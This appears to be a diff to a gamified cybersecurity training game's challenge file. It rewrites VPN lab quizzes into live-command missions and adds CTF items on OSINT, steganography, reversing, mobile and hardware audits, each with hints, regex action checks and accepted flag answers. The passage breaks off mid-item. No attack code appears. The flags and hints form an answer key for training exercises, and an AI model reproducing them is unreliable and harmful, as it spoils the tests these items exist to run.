-      "prompt": "On Linux / CyberDeckOS, after saving /etc/wireguard/wg0.conf with chmod 600, which two-word command brings the wg0 VPN interface online? (Format: \"wg-quick up wg0\")",
+      "missionType": "live-action",
+      "difficultyFeel": "Field Ready",
+      "title": "Lab VPN #03 — Bring Cyber-Range WireGuard Tunnel UP",
+      "prompt": "[⚡ LIVE ACTION] Connect your workstation to the isolated 10.10.0.0/16 Cyber-Range subnet LIVE by executing \"vpn-connect wg0\" (or \"wg-quick up wg0\")!",
       "answers": [
-        "wg-quick up wg0",
-        "sudo wg-quick up wg0"
+        "fs{vpn_connected_wg0}"
       ],
-      "hint": "Run \"vpn-guide\" in TTY0 to review the exact Linux interface bring-up command.",
-      "toolHint": "vpn-guide",
-      "lesson": "wg-quick parses [Interface]/[Peer] blocks, sets PrivateKey, assigns the tunnel IP, applies AllowedIPs routes, and configures DNS cleanly."
+      "actionPatterns": [
+        "^(vpn-connect(\\s+wg0)?|wg-quick\\s+up\\s+wg0)$"
+      ],
+      "actionExample": "vpn-connect wg0",
+      "hint": "Execute live command: vpn-connect wg0",
+      "toolHint": "vpn-connect",
+      "lesson": "Bringing up wg0 assigns your isolated 10.10.24.14/24 lab IP so all 12 Virtual Lab VMs become reachable."
     },
     {
       "num": 204,
@@ -3913,17 +6244,22 @@
       "tierLabel": "EASY",
       "xp": 100,
       "reqRank": 0,
+      "category": "Misc",
       "domain": "VPN Setup & Lab Ops",
-      "title": "Lab VPN #04 — OpenVPN Authenticated Cipher Suite",
-      "prompt": "Modern OpenVPN (.ovpn) lab profiles replace legacy CBC ciphers with a 256-bit authenticated encryption mode that prevents padding oracle & tampering attacks. Name this cipher (e.g. AES-256-...).",
+      "missionType": "live-action",
+      "difficultyFeel": "Warmup",
+      "title": "Lab VPN #04 — Verify Active Tunnel Status",
+      "prompt": "[⚡ LIVE ACTION] Confirm your tunnel interface, lab IP, and zero-leak DNS resolver LIVE by running \"vpn-status\" after connecting!",
       "answers": [
-        "aes-256-gcm",
-        "aes256gcm",
-        "aes-256-gcm"
+        "fs{vpn_status_verified}"
       ],
-      "hint": "Run \"vpn-gen openvpn\" in TTY0 to inspect the cipher directive.",
-      "toolHint": "vpn-gen",
-      "lesson": "AES-256-GCM provides confidentiality AND cryptographic integrity in one pass, making it the gold standard for OpenVPN 2.6+ labs."
+      "actionPatterns": [
+        "^vpn-status$"
+      ],
+      "actionExample": "vpn-status",
+      "hint": "Ensure VPN is connected (\"vpn-connect wg0\"), then execute: vpn-status",
+      "toolHint": "vpn-status",
+      "lesson": "Always verify your active wg0/tun0 IP and DNS routing before scanning authorized lab targets."
     },
     {
       "num": 205,
@@ -3932,16 +6268,22 @@
       "tierLabel": "EASY",
       "xp": 100,
       "reqRank": 0,
+      "category": "Misc",
       "domain": "VPN Setup & Lab Ops",
-      "title": "Lab VPN #05 — Private Cyber-Range Tunnel Interface",
-      "prompt": "Connect your Cyber-Range Lab VPN via \"vpn-connect wg0\" (or inside V-Display -> VPN / WG App), then run \"vpn-status\". What Linux tunnel interface name carries your 10.10.24.14/24 lab IP?",
+      "missionType": "live-action",
+      "difficultyFeel": "Field Ready",
+      "title": "Lab VPN #05 — Enumerate All 12 Virtual Lab VMs",
+      "prompt": "[⚡ LIVE ACTION] With your Lab VPN connected, list all 12 isolated Cyber-Range machines LIVE by running \"boxes\"!",
       "answers": [
-        "wg0",
-        "tun0"
+        "fs{boxes_enumerated_12}"
       ],
-      "hint": "Run \"vpn-connect wg0\" followed by \"vpn-status\" inside TTY0.",
-      "toolHint": "vpn-connect",
-      "lesson": "Verifying your active wg0/tun0 interface IP via \"ip a show wg0\" is always Step 1 before scanning authorized Cyber-Range lab VMs."
+      "actionPatterns": [
+        "^boxes$"
+      ],
+      "actionExample": "boxes",
+      "hint": "Execute live command: boxes",
+      "toolHint": "boxes",
+      "lesson": "Mapping authorized target scope strictly before scanning is fundamental ethical security discipline."
     },
     {
       "num": 206,
@@ -3950,15 +6292,22 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
+      "category": "Misc",
       "domain": "VPN Setup & Lab Ops",
-      "title": "Virtual Lab #06 — DNS Leak Prevention Directive",
-      "prompt": "In a WireGuard [Interface] config, which 3-letter directive forces encrypted queries through your private VPN resolver (10.10.24.1) instead of leaking domains to your local ISP?",
+      "missionType": "live-action",
+      "difficultyFeel": "Tactical",
+      "title": "Virtual Lab #06 — Live Tunnel DNS Leak Lock",
+      "prompt": "[⚡ LIVE ACTION] Lock your WireGuard interface DNS strictly to private lab resolver 10.10.24.1 LIVE via \"patch vpn dns=10.10.24.1\"!",
       "answers": [
-        "dns"
+        "fs{patch_vpn_dns}"
       ],
-      "hint": "3-letter setting inside [Interface] right under Address = ... (\"vpn-gen wireguard\").",
-      "toolHint": "vpn-gen",
-      "lesson": "Without an explicit tunnel DNS directive, OS resolvers often leak internal lab hostnames directly to ISP DNS servers."
+      "actionPatterns": [
+        "^patch\\s+vpn\\s+dns=10\\.10\\.24\\.1$"
+      ],
+      "actionExample": "patch vpn dns=10.10.24.1",
+      "hint": "Execute live command: patch vpn dns=10.10.24.1",
+      "toolHint": "patch",
+      "lesson": "Binding DNS inside [Interface] prevents internal lab hostnames from leaking to ISP resolvers."
     },
     {
       "num": 207,
@@ -3967,17 +6316,22 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
+      "category": "Misc",
       "domain": "VPN Setup & Lab Ops",
-      "title": "Virtual Lab #07 — Firewall Kill-Switch Default Policy",
-      "prompt": "To prevent accidental IP leaks if your VPN tunnel drops mid-investigation, a UFW / nftables kill-switch sets default outbound traffic outside wg0 to which 4-letter action (deny / drop)?",
+      "missionType": "live-action",
+      "difficultyFeel": "Solid Logic",
+      "title": "Virtual Lab #07 — Live UFW/nftables VPN Kill-Switch",
+      "prompt": "[⚡ LIVE ACTION] Enforce a default-deny egress firewall kill-switch outside wg0 LIVE via \"patch vpn killswitch\" (or \"ufw default deny outgoing\")!",
       "answers": [
-        "deny",
-        "drop",
-        "reject"
+        "fs{patch_vpn_killswitch}"
       ],
-      "hint": "Opposite of allow — 4 letters (deny or drop).",
-      "toolHint": "vpn-guide",
-      "lesson": "A strict default-deny egress firewall allowing outbound packets only on wg0 + the VPN server UDP/51820 endpoint stops clearnet leaks."
+      "actionPatterns": [
+        "^(patch\\s+vpn\\s+killswitch|ufw\\s+default\\s+deny\\s+outgoing)$"
+      ],
+      "actionExample": "patch vpn killswitch",
+      "hint": "Execute live command: patch vpn killswitch",
+      "toolHint": "patch",
+      "lesson": "A strict egress kill-switch prevents clearnet IP leaks if a VPN tunnel drops unexpectedly."
     },
     {
       "num": 208,
@@ -3986,17 +6340,22 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
+      "category": "Misc",
       "domain": "VPN Setup & Lab Ops",
-      "title": "Virtual Lab #08 — Lab Gateway Enumeration (lab-vpn-02)",
-      "prompt": "Connect your Lab VPN (\"vpn-connect wg0\") and scan the bastion gateway (\"scan lab-vpn-02\"). Which 4-letter stateful Linux firewall utility enforces the strict egress kill-switch on lab-vpn-02?",
+      "missionType": "live-action",
+      "difficultyFeel": "Tactical",
+      "title": "Virtual Lab #08 — Scan VPN Bastion Gateway (lab-vpn-02)",
+      "prompt": "[⚡ LIVE ACTION] Connect your Lab VPN (\"vpn-connect wg0\") and enumerate the bastion gateway LIVE via \"nmap 10.10.24.10\" or \"scan lab-vpn-02\"!",
       "answers": [
-        "nftables",
-        "ufw",
-        "iptables"
+        "fs{scan_lab_vpn_02}"
       ],
-      "hint": "Connect VPN first (\"vpn-connect wg0\"), then run \"scan lab-vpn-02\" to read the live findings.",
+      "actionPatterns": [
+        "^(scan|nmap)(\\s+-[a-z0-9]+)*\\s+(lab-vpn-02(\\.fs\\.local)?|10\\.10\\.24\\.10)$"
+      ],
+      "actionExample": "scan lab-vpn-02",
+      "hint": "Step 1: vpn-connect wg0  |  Step 2: scan lab-vpn-02 (or nmap 10.10.24.10)",
       "toolHint": "scan",
-      "lesson": "Scanning authorized VPN-isolated lab machines teaches real-world network enumeration and bastion hardening."
+      "lesson": "Enumerating authorized VPN-isolated bastion gateways teaches safe network reconnaissance."
     },
     {
       "num": 209,
@@ -4005,17 +6364,22 @@
       "tierLabel": "HARD",
       "xp": 350,
       "reqRank": 4,
+      "category": "Misc",
       "domain": "VPN Setup & Lab Ops",
-      "title": "Virtual Lab #09 — Zero-Trust Bastion Jump Flag",
-      "prompt": "Inside isolated enterprise Cyber-Range labs, engineers connect through a hardened SSH bastion without copying private keys onto the jump host using OpenSSH ProxyJump. What single uppercase flag invokes ProxyJump (e.g. -J)?",
+      "missionType": "live-action",
+      "difficultyFeel": "Hardcore",
+      "title": "Virtual Lab #09 — Live SSH ProxyJump Bastion Hop",
+      "prompt": "[⚡ LIVE ACTION] Hop through bastion 10.10.24.10 to internal SIEM node 10.10.60.55 WITHOUT copying your private key onto the bastion! Execute LIVE: \"ssh -J bastion@10.10.24.10 analyst@10.10.60.55\"!",
       "answers": [
-        "-j",
-        "j",
-        "proxyjump"
+        "fs{ssh_proxyjump_ok}"
       ],
-      "hint": "ssh <flag> bastion@10.10.24.10 analyst@10.10.60.55 — single letter J.",
-      "toolHint": "vpn-guide",
-      "lesson": "OpenSSH -J (ProxyJump) forwards encrypted TCP streams cleanly through a bastion without ever exposing your SSH private key on the jump server."
+      "actionPatterns": [
+        "^ssh\\s+-j\\s+\\S+@?(10\\.10\\.24\\.10|lab-vpn-02)\\s+\\S+@?(10\\.10\\.60\\.55|lab-soc-10)$"
+      ],
+      "actionExample": "ssh -J bastion@10.10.24.10 analyst@10.10.60.55",
+      "hint": "Execute live command: ssh -J bastion@10.10.24.10 analyst@10.10.60.55",
+      "toolHint": "ssh",
+      "lesson": "OpenSSH -J (ProxyJump) forwards encrypted TCP streams cleanly while keeping private keys strictly on your local workstation."
     },
     {
       "num": 210,
@@ -4024,18 +6388,932 @@
       "tierLabel": "ELITE",
       "xp": 500,
       "reqRank": 6,
-      "domain": "Grandmaster Finale // Zero-Trust Lab",
-      "title": "VIRTUAL LAB FINALE (210/210): Zero-Trust Microsegmentation Seal",
-      "prompt": "FINAL VIRTUAL LAB CAPSTONE (210/210): Connect your Lab VPN (\"vpn-connect wg0\"), enumerate \"scan lab-zero-12\", and name the 2-word defensive security architecture (\"zero trust\" or \"microsegmentation\") that verifies every identity, isolates every VLAN/VM behind encrypted tunnels, and unlocks FULL UNRESTRICTED WORLD CYBER-INTEL!",
+      "category": "Misc",
+      "domain": "Cyber-Range Capstone",
+      "missionType": "live-action",
+      "difficultyFeel": "Brutal",
+      "title": "Virtual Lab #10 — Zero-Trust Defense Core Enumeration",
+      "prompt": "[⚡ LIVE ACTION] Connect your Lab VPN (\"vpn-connect wg0\") and enumerate the Zero-Trust National Defense Core VM LIVE via \"scan lab-zero-12\" (or \"nmap 10.10.99.99\")!",
       "answers": [
+        "fs{scan_lab_zero_12}",
         "zero trust",
-        "zero-trust",
-        "microsegmentation",
-        "zerotrust"
+        "microsegmentation"
       ],
-      "hint": "Run \"vpn-connect wg0\" -> \"scan lab-zero-12\" to inspect the Zero-Trust National Defense Core VM!",
+      "actionPatterns": [
+        "^(scan|nmap)(\\s+-[a-z0-9]+)*\\s+(lab-zero-12(\\.fs\\.local)?|10\\.10\\.99\\.99)$"
+      ],
+      "actionExample": "scan lab-zero-12",
+      "hint": "Connect VPN (\"vpn-connect wg0\"), then run: scan lab-zero-12 (or nmap 10.10.99.99)",
       "toolHint": "scan",
-      "lesson": "CONGRATULATIONS, CISO GRANDMASTER WHITE-HAT! You conquered ALL 210/210 Real-Time Training, VPN Setup, Virtual Cyber-Range & Bug Bounty Challenges (56,450 XP) — FULL UNRESTRICTED WORLD ACCESS & OFFICIAL TIER-1 WALL OF FAME ARE UNLOCKED!"
+      "lesson": "Zero Trust Microsegmentation verifies every identity, workload, and encrypted tunnel continuously."
+    },
+    {
+      "num": 211,
+      "id": "CTF-211",
+      "tier": "easy",
+      "tierLabel": "EASY",
+      "xp": 100,
+      "reqRank": 0,
+      "category": "OSINT",
+      "domain": "OSINT // Cert Transparency",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Field Ready",
+      "title": "OSINT #01: Certificate Transparency Hidden SAN Hunt",
+      "prompt": "[OSINT LAB] Inspect the TLS certificate for \"lab-vault-01.fs.local\" using built-in \"tls-cert lab-vault-01.fs.local\" to uncover a hidden staging subdomain in Subject Alternative Names (SANs) and capture its FS{...} flag!",
+      "answers": [
+        "fs{ct_san_9941}"
+      ],
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: tls-cert lab-vault-01.fs.local",
+      "toolHint": "tls-cert",
+      "lesson": "Certificate Transparency logs publicly record every issued TLS certificate — revealing forgotten dev/staging subdomains."
+    },
+    {
+      "num": 212,
+      "id": "CTF-212",
+      "tier": "easy",
+      "tierLabel": "EASY",
+      "xp": 100,
+      "reqRank": 0,
+      "category": "OSINT",
+      "domain": "OSINT // ASN & WHOIS",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Warmup",
+      "title": "OSINT #02: Attacker Exit Relay ASN Correlation",
+      "prompt": "[OSINT LAB] Correlate the brute-force IP from auth.log (185.220.101.45) using built-in \"whois-lab 185.220.101.45\" and submit its OSINT Correlation FS{...} flag!",
+      "answers": [
+        "fs{asn_205100_exit}"
+      ],
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: whois-lab 185.220.101.45",
+      "toolHint": "whois-lab",
+      "lesson": "Checking ASN/WHOIS ownership immediately tells analysts whether an IP belongs to a Tor/VPN exit, cloud host, or residential ISP."
+    },
+    {
+      "num": 213,
+      "id": "CTF-213",
+      "tier": "easy",
+      "tierLabel": "EASY",
+      "xp": 100,
+      "reqRank": 0,
+      "category": "OSINT",
+      "domain": "OSINT // Commit Forensics",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Field Ready",
+      "title": "OSINT #03: Public Git Commit History Secret Hunt",
+      "prompt": "[OSINT LAB] A developer deleted a hardcoded API token in HEAD, thinking it vanished! Inspect commit history via built-in \"git-log\" and capture the leaked token from commit 7c88d10!",
+      "answers": [
+        "fs{git_hist_7c88}"
+      ],
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: git-log and inspect commit 7c88d10.",
+      "toolHint": "git-log",
+      "lesson": "Deleting a secret in a newer Git commit leaves it forever in commit history — rotate leaked tokens immediately!"
+    },
+    {
+      "num": 214,
+      "id": "CTF-214",
+      "tier": "easy",
+      "tierLabel": "EASY",
+      "xp": 100,
+      "reqRank": 0,
+      "category": "OSINT",
+      "domain": "OSINT // DNS Encoding",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Warmup",
+      "title": "OSINT #04: Passive DNS TXT Base64 Beacon Hunt",
+      "prompt": "[OSINT LAB] Query \"dig c2-sync.fs.local\", grab the Base64 TXT payload, and decode it offline with \"b64dec\" to capture the flag!",
+      "answers": [
+        "fs{osint_dns_txt_b64}"
+      ],
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Chain: dig c2-sync.fs.local -> b64dec <txt_value>",
+      "toolHint": "dig",
+      "lesson": "Adversaries stash stage-1 commands inside DNS TXT records; passive DNS correlation unmasks them cleanly."
+    },
+    {
+      "num": 215,
+      "id": "CTF-215",
+      "tier": "easy",
+      "tierLabel": "EASY",
+      "xp": 100,
+      "reqRank": 0,
+      "category": "Stego",
+      "domain": "Stego // EXIF Metadata",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Field Ready",
+      "title": "Stego #01: Hidden JPEG EXIF User Comment",
+      "prompt": "[STEGO LAB] Inspect \"exiftool banner_exif.jpg\" — a Base64 secret hides inside the EXIF User Comment! Decode it offline via \"b64dec\" to capture the flag!",
+      "answers": [
+        "fs{exif_meta_b64}"
+      ],
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Chain: exiftool banner_exif.jpg -> b64dec <User Comment>",
+      "toolHint": "exiftool",
+      "lesson": "Always inspect EXIF metadata in forensic images AND strip EXIF/GPS tags before publishing photos online!"
+    },
+    {
+      "num": 216,
+      "id": "CTF-216",
+      "tier": "easy",
+      "tierLabel": "EASY",
+      "xp": 100,
+      "reqRank": 0,
+      "category": "Stego",
+      "domain": "Stego // Zero-Width Unicode",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Warmup",
+      "title": "Stego #02: Invisible Zero-Width Unicode Extraction",
+      "prompt": "[STEGO LAB] Inspect \"memo_zwc.txt\" — it looks normal, yet hides 184 invisible U+200B/U+200C codepoints! Extract them live with built-in \"stego zwc memo_zwc.txt\"!",
+      "answers": [
+        "fs{zwc_invisible_text}"
+      ],
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: stego zwc memo_zwc.txt",
+      "toolHint": "stego",
+      "lesson": "Zero-width Unicode characters can watermark confidential leaks or hide covert payloads inside plain text."
+    },
+    {
+      "num": 217,
+      "id": "CTF-217",
+      "tier": "easy",
+      "tierLabel": "EASY",
+      "xp": 100,
+      "reqRank": 0,
+      "category": "Stego",
+      "domain": "Stego // File Carving",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Field Ready",
+      "title": "Stego #03: Appended Archive After PNG IEND",
+      "prompt": "[STEGO LAB] Inspect \"hud_trailer.png\" using built-in \"binwalk hud_trailer.png\" — a hidden ZIP archive was concatenated right after the PNG IEND footer! Submit the carved FS{...} flag!",
+      "answers": [
+        "fs{png_iend_carved}"
+      ],
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: binwalk hud_trailer.png",
+      "toolHint": "binwalk",
+      "lesson": "Image viewers stop rendering at IEND (PNG) or FFD9 (JPEG), letting hidden archives sit invisibly in trailing bytes."
+    },
+    {
+      "num": 218,
+      "id": "CTF-218",
+      "tier": "easy",
+      "tierLabel": "EASY",
+      "xp": 100,
+      "reqRank": 0,
+      "category": "Misc",
+      "domain": "Misc // Field Notes",
+      "missionType": "live-action",
+      "difficultyFeel": "Warmup",
+      "title": "Misc #01: Live CTF Investigation Notebook Setup",
+      "prompt": "[⚡ LIVE ACTION] Follow the Recommended Beginner Path: record your first live investigation note right inside TTY0 by running \"notes add Checked lab-vault-01 recon\" (any note text works!).",
+      "answers": [
+        "fs{notes_recorded}"
+      ],
+      "actionPatterns": [
+        "^notes\\s+add\\s+.{3,}$"
+      ],
+      "actionExample": "notes add Checked lab-vault-01 recon",
+      "hint": "Execute live command: notes add <your observation>",
+      "toolHint": "notes",
+      "lesson": "Professional pentesters and DFIR analysts log every command, hypothesis, and finding systematically."
+    },
+    {
+      "num": 219,
+      "id": "CTF-219",
+      "tier": "easy",
+      "tierLabel": "EASY",
+      "xp": 100,
+      "reqRank": 0,
+      "category": "Misc",
+      "domain": "Misc // Beginner Path",
+      "missionType": "live-action",
+      "difficultyFeel": "Field Ready",
+      "title": "Misc #02: Review Official 9-Category Beginner Roadmap",
+      "prompt": "[⚡ LIVE ACTION] Open TerminalDeck's Built-In Recommended Beginner Path & 9-Category Core Tools Field Manual LIVE by running \"path\" (or \"learn\")!",
+      "answers": [
+        "fs{beginner_path_read}"
+      ],
+      "actionPatterns": [
+        "^(path|learn|roadmap)$"
+      ],
+      "actionExample": "path",
+      "hint": "Execute live command: path",
+      "toolHint": "path",
+      "lesson": "Starting with Easy Web, Forensics, OSINT & Misc before tackling Reversing, Pwn & Hardware builds unstoppable momentum."
+    },
+    {
+      "num": 220,
+      "id": "CTF-220",
+      "tier": "easy",
+      "tierLabel": "EASY",
+      "xp": 100,
+      "reqRank": 0,
+      "category": "OSINT",
+      "domain": "OSINT // RFC Attribution",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Warmup",
+      "title": "OSINT #05: Reverse-Shell Infrastructure WHOIS Lookup",
+      "prompt": "[OSINT LAB] Look up the cron reverse-shell IP (198.51.100.77) via built-in \"whois-lab 198.51.100.77\" and submit its FS{...} OSINT flag!",
+      "answers": [
+        "fs{whois_as64512_77}"
+      ],
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: whois-lab 198.51.100.77",
+      "toolHint": "whois-lab",
+      "lesson": "Correlating outbound C2 IPs against WHOIS/ASN records distinguishes testnets, bulletproof hosts, and hijacked servers."
+    },
+    {
+      "num": 221,
+      "id": "CTF-221",
+      "tier": "normal",
+      "tierLabel": "NORMAL",
+      "xp": 200,
+      "reqRank": 2,
+      "category": "Stego",
+      "domain": "Stego // LSB Bit-Plane",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Solid Logic",
+      "title": "Stego #04: PNG Least-Significant-Bit Recovery",
+      "prompt": "[STEGO LAB] Run \"stego lsb signal_lsb.png\" to extract hidden bits from the RGB least-significant bit planes, then decode the hex stream via \"hex2txt\"!",
+      "answers": [
+        "fs{lsb_bitplane_01}"
+      ],
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Chain: stego lsb signal_lsb.png -> hex2txt <hex>",
+      "toolHint": "stego",
+      "lesson": "Modifying the least significant bit of pixel channels hides data invisibly to human eyes while remaining detectable via statistical steganalysis."
+    },
+    {
+      "num": 222,
+      "id": "CTF-222",
+      "tier": "normal",
+      "tierLabel": "NORMAL",
+      "xp": 200,
+      "reqRank": 2,
+      "category": "Stego",
+      "domain": "Stego // Audio Forensics",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Tactical",
+      "title": "Stego #05: WAV 18kHz Spectrogram Morse Decode",
+      "prompt": "[STEGO LAB] Inspect \"exiftool radar_audio.wav\" to read the 18kHz spectrogram Morse tone, then decode it with \"morse-dec\"!",
+      "answers": [
+        "stego wave",
+        "stegowave"
+      ],
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Chain: exiftool radar_audio.wav -> morse-dec <morse>",
+      "toolHint": "exiftool",
+      "lesson": "Ultrasonic audio spectrograms and RIFF chunks can carry hidden messages outside normal hearing range."
+    },
+    {
+      "num": 223,
+      "id": "CTF-223",
+      "tier": "normal",
+      "tierLabel": "NORMAL",
+      "xp": 200,
+      "reqRank": 2,
+      "category": "Stego",
+      "domain": "Stego // Audio Carving",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Solid Logic",
+      "title": "Stego #06: WAV RIFF LIST/INFO Chunk Carving",
+      "prompt": "[STEGO LAB] Scan \"radar_audio.wav\" with built-in \"binwalk radar_audio.wav\" to inspect its hidden LIST/INFO metadata chunk and capture the FS{...} flag!",
+      "answers": [
+        "fs{wav_spectro_18k}"
+      ],
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: binwalk radar_audio.wav",
+      "toolHint": "binwalk",
+      "lesson": "Binary container formats like RIFF/WAV, PNG, and PDF support arbitrary auxiliary metadata chunks."
+    },
+    {
+      "num": 224,
+      "id": "CTF-224",
+      "tier": "normal",
+      "tierLabel": "NORMAL",
+      "xp": 200,
+      "reqRank": 2,
+      "category": "Reversing",
+      "domain": "Reversing // Static Math",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Tactical",
+      "title": "Reversing #01: ELF64 License Serial Equation",
+      "prompt": "[REVERSING LAB] Inspect \"license_check.elf\" using \"objdump license_check.elf\" (or \"decompile license_check.elf\"). Solve the exact integer x where (x * 3) + 42 == 357 and submit FS{REV_MATH_<x>}!",
+      "answers": [
+        "fs{rev_math_105}",
+        "105"
+      ],
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: decompile license_check.elf -> solve (357 - 42) / 3 = 105 -> flag FS{REV_MATH_105}",
+      "toolHint": "objdump",
+      "lesson": "Reading basic x86-64 arithmetic (imul, add, cmp) lets reverse engineers understand validation logic without brute-forcing."
+    },
+    {
+      "num": 225,
+      "id": "CTF-225",
+      "tier": "normal",
+      "tierLabel": "NORMAL",
+      "xp": 200,
+      "reqRank": 2,
+      "category": "Reversing",
+      "domain": "Reversing // Python Bytecode",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Solid Logic",
+      "title": "Reversing #02: Obfuscated Python Dropper Bytecode",
+      "prompt": "[REVERSING LAB] Inspect \"obf_dropper.py\" via \"decompile obf_dropper.py\" (or \"objdump obf_dropper.py\"), reverse the string (\"[:: -1]\") via \"rev\", then decode with \"b64dec\"!",
+      "answers": [
+        "fs{py_bytecode_rev}"
+      ],
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Chain: decompile obf_dropper.py -> rev <str> -> b64dec <out>",
+      "toolHint": "decompile",
+      "lesson": "Decompiling Python bytecode and unwrapping string slices exposes hidden dropper payloads safely without executing them."
+    },
+    {
+      "num": 226,
+      "id": "CTF-226",
+      "tier": "normal",
+      "tierLabel": "NORMAL",
+      "xp": 200,
+      "reqRank": 2,
+      "category": "Reversing",
+      "domain": "Reversing // Static XOR",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Tactical",
+      "title": "Reversing #03: Stripped ELF XOR Config Loop",
+      "prompt": "[REVERSING LAB] Inspect \"xor_vault.bin\" via \"objdump xor_vault.bin\" — find the XOR key in register BL (0x4D) and decrypt .rodata enc_bytes using \"xor 0x4D <hex>\"!",
+      "answers": [
+        "fs{rev_xor_4d}"
+      ],
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Chain: objdump xor_vault.bin -> xor 0x4d <enc_bytes>",
+      "toolHint": "objdump",
+      "lesson": "Spotting single-byte XOR decryption loops in disassembly lets analysts extract embedded C2 configs statically."
+    },
+    {
+      "num": 227,
+      "id": "CTF-227",
+      "tier": "normal",
+      "tierLabel": "NORMAL",
+      "xp": 200,
+      "reqRank": 2,
+      "category": "Mobile & Hardware",
+      "domain": "Mobile & Hardware // Android",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Solid Logic",
+      "title": "Mobile #01: Android APK Manifest & Strings Audit",
+      "prompt": "[MOBILE LAB] Audit \"fintech_lab.apk\" using \"apk-inspect fintech_lab.apk\" — spot android:debuggable=\"true\", exported WebView, and decode api_pin_hash_b64 via \"b64dec\"!",
+      "answers": [
+        "fs{apk_exported_false}"
+      ],
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Chain: apk-inspect fintech_lab.apk -> b64dec <api_pin_hash_b64>",
+      "toolHint": "apk-inspect",
+      "lesson": "Static APK analysis (AndroidManifest.xml + resources) catches exported components, debuggable flags, and embedded secrets immediately."
+    },
+    {
+      "num": 228,
+      "id": "CTF-228",
+      "tier": "normal",
+      "tierLabel": "NORMAL",
+      "xp": 200,
+      "reqRank": 2,
+      "category": "Mobile & Hardware",
+      "domain": "Mobile & Hardware // iOS",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Tactical",
+      "title": "Mobile #02: iOS Info.plist ATS & Keychain Audit",
+      "prompt": "[MOBILE LAB] Audit \"ios_wallet.plist\" via \"plist-inspect ios_wallet.plist\" — spot NSAllowsArbitraryLoads=true, weak Keychain accessibility, and decode LabAuditToken via \"rot13\"!",
+      "answers": [
+        "fs{ios_ats_strict}"
+      ],
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Chain: plist-inspect ios_wallet.plist -> rot13 <LabAuditToken>",
+      "toolHint": "plist-inspect",
+      "lesson": "Keep App Transport Security (ATS) strictly enabled and store secrets with kSecAttrAccessibleWhenUnlockedThisDeviceOnly."
+    },
+    {
+      "num": 229,
+      "id": "CTF-229",
+      "tier": "normal",
+      "tierLabel": "NORMAL",
+      "xp": 200,
+      "reqRank": 2,
+      "category": "Mobile & Hardware",
+      "domain": "Mobile & Hardware // IoT BLE",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Solid Logic",
+      "title": "Hardware #01: Smart-Lock BLE GATT Unauthenticated Audit",
+      "prompt": "[HARDWARE LAB] Inspect \"smartlock_ble.gatt\" via \"firmware-inspect smartlock_ble.gatt\" — spot the unauthenticated WRITE_WITHOUT_RESPONSE characteristic and decode Char 0xFF12 via \"b32dec\"!",
+      "answers": [
+        "fs{ble_gatt_auth}"
+      ],
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Chain: firmware-inspect smartlock_ble.gatt -> b32dec <Char 0xFF12 value>",
+      "toolHint": "firmware-inspect",
+      "lesson": "BLE IoT devices must require LE Secure Connections bonding + cryptographic challenge-response nonces on write characteristics."
+    },
+    {
+      "num": 230,
+      "id": "CTF-230",
+      "tier": "normal",
+      "tierLabel": "NORMAL",
+      "xp": 200,
+      "reqRank": 2,
+      "category": "Mobile & Hardware",
+      "domain": "Mobile & Hardware // Router FW",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Tactical",
+      "title": "Hardware #02: Router Firmware UART & NV_RAM Extraction",
+      "prompt": "[HARDWARE LAB] Inspect \"router_fw_v2.bin\" via \"firmware-inspect router_fw_v2.bin\" — spot the unauthenticated 115200-baud UART root shell and decode NV_RAM_KEY via \"hex2txt\"!",
+      "answers": [
+        "fs{uart_115200_lock}"
+      ],
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Chain: firmware-inspect router_fw_v2.bin -> hex2txt <NV_RAM_KEY>",
+      "toolHint": "firmware-inspect",
+      "lesson": "Hardening embedded hardware requires disabling production UART shells, blowing JTAG/SWD debug fuses, and signing firmware images."
+    },
+    {
+      "num": 231,
+      "id": "CTF-231",
+      "tier": "normal",
+      "tierLabel": "NORMAL",
+      "xp": 200,
+      "reqRank": 2,
+      "category": "Pwn",
+      "domain": "Pwn // Binary Defense",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Solid Logic",
+      "title": "Pwn Defense #01: ELF Mitigation Checksec Audit",
+      "prompt": "[BINARY DEFENSE] Run built-in \"checksec legacy_auth.elf\" to inspect its compiler protections (RELRO, Stack Canary, NX, PIE) and submit its AUDIT_FLAG!",
+      "answers": [
+        "fs{checksec_no_canary_nx}"
+      ],
+      "actionPatterns": [],
+      "actionExample": "",
